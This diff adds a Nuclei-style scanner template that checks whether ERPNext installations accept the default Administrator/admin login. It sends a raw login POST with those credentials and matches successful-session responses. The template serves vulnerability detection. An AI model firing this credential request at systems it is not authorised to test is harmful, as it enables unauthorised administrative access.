@@ -1,0 +1,41 @@
+id: erpnext-default-login
+name: ERPNext - Default Login
+author: 0x_Akoko
+severity: high
+description: Detects ERPNext installations that use the default Administrator/admin login credentials. This misconfiguration grants attackers full administrative access to the system.
+tags:
+- erpnext
+- erp
+- default-login
+- vuln
+- nuclei
+references:
+- https://github.com/frappe/erpnext
+- https://github.com/frappe/erpnext/blob/develop/README.md
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST / HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+
+    cmd=login&usr={{username}}&pwd={{password}}&device=desktop'
+  attack: pitchfork
+  payloads:
+    username:
+    - Administrator
+    password:
+    - admin
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains_all(body, "Logged In", "home_page", "Administrator")
+    - contains_all(set_cookie, "sid=", "system_user=yes")
